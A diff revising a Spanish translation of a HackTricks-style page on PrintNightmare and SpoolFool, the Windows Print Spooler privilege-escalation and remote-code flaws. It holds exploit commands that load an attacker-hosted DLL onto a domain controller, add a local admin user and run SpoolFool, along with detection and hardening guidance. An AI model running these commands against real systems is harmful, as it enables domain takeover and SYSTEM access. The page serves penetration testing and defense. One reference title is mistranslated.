@@ -1,29 +1,29 @@
-# PrintNightmare (RCE/LPE del Windows Print Spooler)
+# <span class="translation-source-anchor" id="printnightmare-windows-print-spooler-rcelpe"></span>PrintNightmare (RCE/LPE del administrador de impresión de Windows)
 
 {{#include ../../banners/hacktricks-training.md}}
 
-> PrintNightmare es el nombre colectivo que se da a una familia de vulnerabilidades del servicio **Print Spooler** de Windows que permiten la **ejecución de código arbitrario como SYSTEM** y, cuando se puede acceder al spooler mediante RPC, la **ejecución remota de código (RCE) en controladores de dominio y servidores de archivos**. Las CVE más explotadas son **CVE-2021-1675** (clasificada inicialmente como LPE) y **CVE-2021-34527** (RCE completa). Vulnerabilidades posteriores, como **CVE-2021-34481 (“Point & Print”)** y **CVE-2022-21999 (“SpoolFool”)**, demuestran que la superficie de ataque sigue estando lejos de cerrarse.
+> PrintNightmare es el nombre colectivo que se da a una familia de vulnerabilidades en el servicio Windows **Administrador de impresión** que permiten la **ejecución de código arbitrario como SYSTEM** y, cuando se puede acceder al administrador de impresión a través de RPC, **ejecución remota de código (RCE) en controladores de dominio y servidores de archivos**. Los CVE más explotados son **CVE-2021-1675** (clasificado inicialmente como LPE) y **CVE-2021-34527** (RCE completa). Problemas posteriores, como **CVE-2021-34481 («Point & Print»)** y **CVE-2022-21999 («SpoolFool»)** , demuestran que la superficie de ataque sigue estando lejos de cerrarse.
 
-Si buscas **forzar la autenticación / hacer relay** mediante el spooler en lugar de **RCE/LPE basada en drivers**, consulta [esta otra página sobre el abuso de la coerción de impresoras](printers-spooler-service-abuse.md). Esta página se centra en **cargar drivers / DLL como SYSTEM**.
+Si buscas **forzar la autenticación o realizar una retransmisión** a través del administrador de impresión, en lugar de **RCE/LPE mediante controladores**, consulta [esta otra página sobre el abuso de la coerción de impresoras](printers-spooler-service-abuse.md). Esta página se centra en **cargar controladores/DLL como SYSTEM**.
 
 ---
 
-## 1. Componentes vulnerables y CVE
+## <span class="translation-source-anchor" id="1-vulnerable-components--cves"></span>1. Componentes vulnerables y CVE
 
-| Año | CVE | Nombre corto | Primitiva | Notas |
+| Año | CVE | Nombre abreviado | Primitiva | Notas |
 |------|-----|------------|-----------|-------|
-|2021|CVE-2021-1675|“PrintNightmare #1”|LPE|Corregida en la CU de junio de 2021, pero el parche se omitió mediante CVE-2021-34527|
-|2021|CVE-2021-34527|“PrintNightmare”|RCE/LPE|`AddPrinterDriverEx` permite a usuarios autenticados cargar un DLL de driver desde un recurso compartido remoto; después de agosto de 2021, esto suele requerir políticas de Point & Print debilitadas|
-|2021|CVE-2021-34481|“Point & Print”|LPE|Instalación de drivers sin firmar por usuarios no administradores|
-|2022|CVE-2022-21999|“SpoolFool”|LPE|Creación de directorios arbitrarios → colocación de DLL; funciona después de los parches de 2021|
+|2021|CVE-2021-1675|«PrintNightmare n.º 1»|LPE|Corregido en la actualización acumulativa de junio de 2021, pero eludido mediante CVE-2021-34527|
+|2021|CVE-2021-34527|«PrintNightmare»|RCE/LPE|`AddPrinterDriverEx` permite a los usuarios autenticados cargar una DLL de controlador desde un recurso compartido remoto; después de agosto de 2021, normalmente esto requiere políticas debilitadas de Point & Print|
+|2021|CVE-2021-34481|«Point & Print»|LPE|Instalación de controladores sin firmar por usuarios que no son administradores|
+|2022|CVE-2022-21999|“SpoolFool”|LPE|Creación arbitraria de directorios → instalación de DLL – funciona tras los parches de 2021|
 
-Todas abusan de uno de los **métodos RPC MS-RPRN / MS-PAR** (`RpcAddPrinterDriver`, `RpcAddPrinterDriverEx`, `RpcAsyncAddPrinterDriver`) o de relaciones de confianza dentro de **Point & Print**.
+Todos abusan de uno de los **métodos RPC MS-RPRN / MS-PAR** (`RpcAddPrinterDriver`, `RpcAddPrinterDriverEx`, `RpcAsyncAddPrinterDriver`) o de las relaciones de confianza dentro de **Point & Print**.
 
-## 2. Técnicas de explotación
+## <span class="translation-source-anchor" id="2-exploitation-techniques"></span>2. Técnicas de explotación
 
-### 2.1 Comprometer remotamente un controlador de dominio (CVE-2021-34527)
+### <span class="translation-source-anchor" id="21-remote-domain-controller-compromise-cve-2021-34527"></span>2.1 Compromiso remoto del controlador de dominio (CVE-2021-34527)
 
-Un usuario de dominio autenticado pero **sin privilegios** puede ejecutar DLL arbitrarios como **NT AUTHORITY\SYSTEM** en un spooler remoto (a menudo el controlador de dominio) mediante:
+Un usuario de dominio autenticado pero **sin privilegios** puede ejecutar DLL arbitrarias como **NT AUTHORITY\SYSTEM** en un spooler remoto (a menudo, el controlador de dominio) mediante:
 
 ```powershell
 # 1. Host malicious driver DLL on a share the victim can reach
@@ -35,20 +35,20 @@ python3 CVE-2021-1675.py victim_DC.domain.local  'DOMAIN/user:Password!' \
        '\\attacker_IP\share\evil.dll'
 ```
 
-Los PoC más conocidos incluyen **CVE-2021-1675.py** (Python/Impacket), **SharpPrintNightmare.exe** (C#) y los módulos `misc::printnightmare / lsa::addsid` de Benjamin Delpy en **mimikatz**.
+Entre los PoC populares se incluyen **CVE-2021-1675.py** (Python/Impacket), **SharpPrintNightmare.exe** (C#) y los módulos `misc::printnightmare / lsa::addsid` de Benjamin Delpy en **mimikatz**.
 
-### 2.2 Escalada local de privilegios (cualquier versión de Windows compatible, 2021-2024)
+### <span class="translation-source-anchor" id="22-local-privilege-escalation-any-supported-windows-2021-2024"></span>2.2 Escalada local de privilegios (cualquier versión compatible de Windows, 2021-2024)
 
-Se puede llamar a la misma API **localmente** para cargar un driver desde `C:\Windows\System32\spool\drivers\x64\3\` y obtener privilegios de SYSTEM:
+Se puede llamar a la misma API **localmente** para cargar un controlador desde `C:\Windows\System32\spool\drivers\x64\3\` y obtener privilegios de SYSTEM:
 
 ```powershell
 Import-Module .\Invoke-Nightmare.ps1
 Invoke-Nightmare -NewUser hacker -NewPassword P@ssw0rd!
 ```
 
-### 2.3 Triaje moderno en hosts parcheados
+### <span class="translation-source-anchor" id="23-modern-triage-on-patched-hosts"></span>2.3 Análisis moderno en equipos con parches
 
-En un host totalmente actualizado, los PoC públicos de PrintNightmare suelen fallar porque Windows ahora instala por defecto los controladores de impresora **solo para administradores** (`RestrictDriverInstallationToAdministrators=1` desde el 10 de agosto de 2021). Antes de lanzar un exploit contra un objetivo, comprueba primero si el entorno revirtió ese cambio de seguridad para implementaciones de impresoras heredadas:<sup>[[3]](#references)</sup>
+En un equipo completamente actualizado, los PoC públicos de PrintNightmare suelen fallar porque ahora Windows usa de forma predeterminada la instalación de controladores de impresora **solo para administradores** (`RestrictDriverInstallationToAdministrators=1` desde el 10 de agosto de 2021). Antes de lanzar un exploit contra un objetivo, comprueba primero si el entorno revirtió ese cambio de seguridad para permitir implementaciones de impresoras heredadas:<sup>[[3]](#references)</sup>
 
 ```cmd
 reg query "HKLM\Software\Policies\Microsoft\Windows NT\Printers\PointAndPrint"
@@ -65,7 +65,7 @@ Desde Linux, confirma rápidamente que el objetivo expone las interfaces RPC de 
 rpcdump.py @TARGET | egrep 'MS-RPRN|MS-PAR'
 ```
 
-Algunas herramientas públicas más recientes también ofrecen un flujo de trabajo más seguro de **verificación/listado** antes de enviar una DLL:
+Algunas herramientas públicas más recientes también ofrecen un flujo de trabajo más seguro de **comprobación/listado** antes de enviar una DLL:
 
 ```bash
 python3 printnightmare.py -check 'DOMAIN/user:Password@TARGET'
@@ -74,22 +74,22 @@ python3 printnightmare.py -list  'DOMAIN/user:Password@TARGET'
 
 > Si obtienes `RPC_E_ACCESS_DENIED` (`0x8001011b`) como usuario con pocos privilegios, normalmente estás viendo el comportamiento predeterminado posterior a 2021, no un fallo de transporte.
 
-> En Windows 11 22H2 y versiones posteriores, la impresión remota usa **RPC over TCP** de forma predeterminada, y **RPC over named pipes** (`\PIPE\spoolss`) está deshabilitado, salvo que se vuelva a habilitar explícitamente. Algunos PoC antiguos y notas de laboratorio aún dan por hecho que se puede acceder a la named pipe.<sup>[[4]](#references)</sup>
+> En Windows 11 22H2 y versiones posteriores, así como en compilaciones cliente más recientes, la impresión remota usa de forma predeterminada **RPC a través de TCP** y **RPC a través de canalizaciones con nombre** (`\PIPE\spoolss`) está deshabilitado, salvo que se vuelva a habilitar explícitamente. Algunos PoC antiguos y notas de laboratorio siguen dando por hecho que se puede acceder a la canalización con nombre.<sup>[[4]](#references)</sup>
 
-### 2.4 Abuso de Package Point & Print en redes “parcheadas”
+### <span class="translation-source-anchor" id="24-package-point--print-abuse-on-patched-networks"></span>2.4 Abuso de Package Point & Print en redes «con parches»
 
-Muchos entornos empresariales siguieron siendo **vulnerables por política** después de los parches originales de 2021, porque los flujos de trabajo de helpdesk o de servidores de impresión aún requerían que los usuarios sin privilegios de administrador instalaran o actualizaran drivers. En la práctica, el playbook ofensivo pasa a ser:
+Muchos entornos empresariales siguieron siendo **vulnerables debido a sus políticas** después de los parches originales de 2021, porque los flujos de trabajo de soporte técnico o de servidores de impresión aún requerían que usuarios sin privilegios de administrador instalaran o actualizaran controladores. En la práctica, el manual de ataque pasa a ser:
 
-- Si los avisos de seguridad están completamente deshabilitados, **el método clásico de PrintNightmare con DLL arbitraria** sigue siendo el camino más directo.
-- Si `Only use Package Point and Print` está habilitado, normalmente se necesita pivotar a una ruta con un **driver firmado compatible con paquetes**, en lugar de soltar una DLL sin más.<sup>[[3]](#references)</sup>
-- Una investigación de 2024 mostró que **`Package Point and Print - Approved servers` no constituye por sí sola un límite de confianza estricto**: si un atacante puede suplantar o secuestrar la resolución de nombres de uno de los servidores de impresión aprobados, las víctimas aún pueden ser redirigidas a un servidor malicioso que cumpla las comprobaciones de la política.<sup>[[4]](#references)</sup>
-- Incluso combinar el endurecimiento de UNC con RPC-over-SMB forzado puede ser poco fiable, porque los clientes modernos pueden **recurrir a RPC over TCP**.<sup>[[4]](#references)</sup>
+- Si las indicaciones de seguridad están completamente deshabilitadas, **el método clásico de PrintNightmare con DLL arbitraria** sigue siendo el camino más corto.
+- Si está habilitada la opción `Only use Package Point and Print`, normalmente tendrás que recurrir a un método con **un controlador firmado compatible con paquetes** , en lugar de soltar una DLL sin más.<sup>[[3]](#references)</sup>
+- Las investigaciones de 2024 demostraron que **`Package Point and Print - Approved servers` no constituye por sí sola un límite de confianza estricto**: si un atacante puede suplantar o secuestrar la resolución de nombres de uno de los servidores de impresión aprobados, las víctimas aún pueden ser redirigidas a un servidor malicioso que cumpla las comprobaciones de la política.<sup>[[4]](#references)</sup>
+- Incluso combinar el endurecimiento de UNC con RPC sobre SMB forzado puede ser poco fiable, porque los clientes modernos pueden **recurrir a RPC sobre TCP**.<sup>[[4]](#references)</sup>
 
-Por eso, la explotación moderna al estilo PrintNightmare suele consistir más en **abusar de la política empresarial de despliegue de impresoras** que en repetir sin cambios el PoC original de 2021.
+Por eso, la explotación moderna al estilo PrintNightmare suele consistir más en **abusar de la directiva de implementación de impresoras empresariales** que en repetir sin cambios el PoC original de 2021.
 
-### 2.5 SpoolFool (CVE-2022-21999) – eludir las correcciones de 2021
+### <span class="translation-source-anchor" id="25-spoolfool-cve-2022-21999--bypassing-2021-fixes"></span>2.5 SpoolFool (CVE-2022-21999): elude las correcciones de 2021
 
-Los parches de Microsoft de 2021 bloquearon la carga remota de drivers, pero **no endurecieron los permisos de directorio**. SpoolFool abusa del parámetro `SpoolDirectory` para crear un directorio arbitrario en `C:\Windows\System32\spool\drivers\`, dejar allí una DLL de payload y forzar al spooler a cargarla:<sup>[[2]](#references)</sup>
+Los parches de Microsoft de 2021 bloquearon la carga remota de controladores, pero **no reforzaron los permisos de directorio**. SpoolFool abusa del parámetro `SpoolDirectory` para crear un directorio arbitrario en `C:\Windows\System32\spool\drivers\`, deposita una DLL de carga útil y fuerza al administrador de impresión a cargarla:<sup>[[2]](#references)</sup>
 
 ```powershell
 # Binary version (local exploit)
@@ -99,55 +99,55 @@ SpoolFool.exe -dll add_user.dll
 Import-Module .\SpoolFool.ps1 ; Invoke-SpoolFool -dll add_user.dll
 ```
 
-> El exploit funciona en Windows 7 → Windows 11 y Server 2012R2 → 2022 completamente actualizados antes de las actualizaciones de febrero de 2022<sup>[[2]](#references)</sup>
+> El exploit funciona en Windows 7 → Windows 11 y Server 2012R2 → 2022 con todos los parches, antes de las actualizaciones de febrero de 2022<sup>[[2]](#references)</sup>
 
 ---
 
-## 3. Detección y hunting
+## <span class="translation-source-anchor" id="3-detection--hunting"></span>3. Detección y búsqueda de amenazas
 
-* **Registros de PrintService**: habilita el canal *Microsoft-Windows-PrintService/Operational* y busca el **Event ID 316** (controlador agregado/actualizado; suele incluir los nombres de las DLL) tanto en intentos exitosos como fallidos. Combínalo con **Event ID 808/811** para detectar errores sospechosos al cargar módulos/controladores del spooler.
-* **Sysmon**: `Event ID 7` (imagen cargada) o `11/23` (escritura/eliminación de archivos) dentro de `C:\Windows\System32\spool\drivers\*` cuando el proceso padre sea **spoolsv.exe**.
-* **Linaje de procesos**: genera una alerta cada vez que **spoolsv.exe** inicie `cmd.exe`, `rundll32.exe`, PowerShell o cualquier proceso secundario inesperado y sin firmar.
-* **Telemetría de red**: las conexiones SMB inesperadas de **spoolsv.exe** a recursos compartidos controlados por un atacante o el tráfico RPC de impresora inusual desde servidores que no deberían funcionar como servidores de impresión son indicios de alto valor.
+* **Registros de PrintService** : habilite el canal *Microsoft-Windows-PrintService/Operational* y busque el **evento 316** (controlador agregado o actualizado; suele incluir los nombres de las DLL) tanto en los intentos exitosos como en los fallidos. Combínelo con los **eventos 808/811** para detectar fallos sospechosos al cargar módulos o controladores del administrador de impresión.
+* **Sysmon** : `Event ID 7` (imagen cargada) o `11/23` (escritura o eliminación de archivos) dentro de `C:\Windows\System32\spool\drivers\*` cuando el proceso principal sea **spoolsv.exe**.
+* **Linaje de procesos** : genere una alerta siempre que **spoolsv.exe** inicie `cmd.exe`, `rundll32.exe`, PowerShell o cualquier proceso secundario sin firma que no sea habitual.
+* **Telemetría de red** : las solicitudes SMB inesperadas de `spoolsv.exe` a recursos compartidos controlados por un atacante, o el tráfico RPC de impresoras inusual procedente de servidores que no deberían funcionar como servidores de impresión, son pistas de gran valor.
 
-## 4. Mitigación y hardening
+## <span class="translation-source-anchor" id="4-mitigation--hardening"></span>4. Mitigación y refuerzo de la seguridad
 
-1. **¡Aplica los parches!**: instala la última actualización acumulativa en todos los hosts Windows que tengan instalado el servicio Print Spooler.
-2. **Deshabilita el spooler donde no sea necesario**, especialmente en los controladores de dominio:
+1. **Aplicar parches!** : instale la actualización acumulativa más reciente en cada equipo Windows que tenga instalado el servicio Administrador de impresión.
+2. **Deshabilite el administrador de impresión cuando no sea necesario**, especialmente en los controladores de dominio:
    ```powershell
    Stop-Service Spooler -Force
    Set-Service Spooler -StartupType Disabled
    ```
-3. **Bloquea las conexiones remotas** y permite la impresión local: Directiva de grupo: `Computer Configuration → Administrative Templates → Printers → Allow Print Spooler to accept client connections = Disabled`.
-4. **Mantén Point & Print solo para administradores** configurando:
+3. **Bloquee las conexiones remotas** y permita la impresión local: Directiva de grupo: `Computer Configuration → Administrative Templates → Printers → Allow Print Spooler to accept client connections = Disabled`.
+4. **Restrinja Point & Print a los administradores** mediante la siguiente configuración:
    ```cmd
    reg add "HKLM\Software\Policies\Microsoft\Windows NT\Printers\PointAndPrint" \
            /v RestrictDriverInstallationToAdministrators /t REG_DWORD /d 1 /f
    ```
-   Guía detallada en Microsoft KB5005652<sup>[[1]](#references)</sup>
-5. Si los requisitos del negocio obligan a establecer `RestrictDriverInstallationToAdministrators=0`, considera cualquier otra política de impresoras únicamente una **mitigación parcial**. Como mínimo, prefiere **package-aware drivers**, habilita **Only use Package Point and Print** y limita **Package Point and Print - Approved servers** a servidores de impresión explícitos del bosque.<sup>[[3]](#references)</sup>
-6. **No reviertas la privacidad de RPC de impresoras** solo para solucionar las asignaciones de impresoras que no funcionan. Los entornos que establecen `RpcAuthnLevelPrivacyEnabled=0` están deshaciendo las medidas de hardening añadidas para **CVE-2021-1678** y, por lo general, merecen un escrutinio adicional durante una evaluación.<sup>[[4]](#references)</sup>
+   Instrucciones detalladas en Microsoft KB5005652<sup>[[1]](#references)</sup>
+5. Si los requisitos empresariales obligan a establecer `RestrictDriverInstallationToAdministrators=0`, considere cualquier otra directiva de impresora únicamente una **mitigación parcial**. Como mínimo, prefiera **controladores compatibles con paquetes**, habilite **Usar solo Point and Print con paquetes** y limite **Servidores aprobados para Point and Print con paquetes** a servidores de impresión explícitos del bosque.<sup>[[3]](#references)</sup>
+6. **No revierta la privacidad de RPC de impresoras** solo para solucionar asignaciones de impresoras defectuosas. Los entornos que establecen `RpcAuthnLevelPrivacyEnabled=0` están deshaciendo el refuerzo de seguridad añadido para **CVE-2021-1678** y, por lo general, merecen un escrutinio adicional durante una evaluación.<sup>[[4]](#references)</sup>
 
 ---
 
-## 5. Investigación y herramientas relacionadas
+## <span class="translation-source-anchor" id="5-related-research--tools"></span>5. Investigación y herramientas relacionadas
 
-* Módulos de [mimikatz `printnightmare`](https://github.com/gentilkiwi/mimikatz/tree/master/modules)
-* [`ly4k/PrintNightmare`](https://github.com/ly4k/PrintNightmare): implementación estándar de Impacket con modos `-check`, `-list` y `-delete`
-* [`m8sec/CVE-2021-34527`](https://github.com/m8sec/CVE-2021-34527): wrapper con entrega SMB integrada, compatibilidad con varios objetivos y modos `MS-RPRN` / `MS-PAR`
+* Módulos [mimikatz `printnightmare`](https://github.com/gentilkiwi/mimikatz/tree/master/modules)
+* [`ly4k/PrintNightmare`](https://github.com/ly4k/PrintNightmare): implementación estándar de Impacket con los modos `-check`, `-list` y `-delete`
+* [`m8sec/CVE-2021-34527`](https://github.com/m8sec/CVE-2021-34527): envoltorio con entrega SMB integrada, compatibilidad con múltiples objetivos y modos `MS-RPRN` / `MS-PAR`
 * SharpPrintNightmare (C#) / Invoke-Nightmare (PowerShell)
-* [`Concealed Position`](https://github.com/jacob-baines/concealed_position): abuso de un controlador de impresora vulnerable propio mediante package Point & Print
-* Exploit y write-up de SpoolFool
-* Micropatches de 0patch para SpoolFool y otros errores del spooler
+* [`Concealed Position`](https://github.com/jacob-baines/concealed_position): abuso de controladores de impresora vulnerables propios mediante Point & Print con paquetes
+* Exploit y análisis de SpoolFool
+* Microparches de 0patch para SpoolFool y otros fallos del spooler
 
-Si quieres **forzar la autenticación** mediante el spooler en lugar de cargar un controlador, ve a [printer spooler service abuse](printers-spooler-service-abuse.md).
+Si quieres **forzar la autenticación** mediante el spooler en lugar de cargar un controlador, ve a [abuso del servicio del spooler de impresión](printers-spooler-service-abuse.md).
 
 ---
 
 ## <span class="translation-source-anchor" id="references"></span>Referencias
 
-- [1] [Microsoft – KB5005652: Administrar el nuevo comportamiento predeterminado de instalación de controladores de Point and Print](https://support.microsoft.com/en-us/topic/kb5005652-manage-new-point-and-print-default-driver-installation-behavior-cve-2021-34481-873642bf-2634-49c5-a23b-6d8e9a302872)
-- [2] [Oliver Lyak – SpoolFool: CVE-2022-21999](https://github.com/ly4k/SpoolFool)
+- [1] [Microsoft – KB5005652: Administrar el nuevo comportamiento predeterminado de instalación de controladores con Point & Print](https://support.microsoft.com/en-us/topic/kb5005652-manage-new-point-and-print-default-driver-installation-behavior-cve-2021-34481-873642bf-2634-49c5-a23b-6d8e9a302872)
+- [2] [Oliver Lyak – Tonto de la cola de impresión: CVE-2022-21999](https://github.com/ly4k/SpoolFool)
 - [3] [itm4n – Guía práctica de PrintNightmare en 2024](https://itm4n.github.io/printnightmare-exploitation/)
 - [4] [itm4n – PrintNightmare aún no ha terminado](https://itm4n.github.io/printnightmare-not-over/)
 
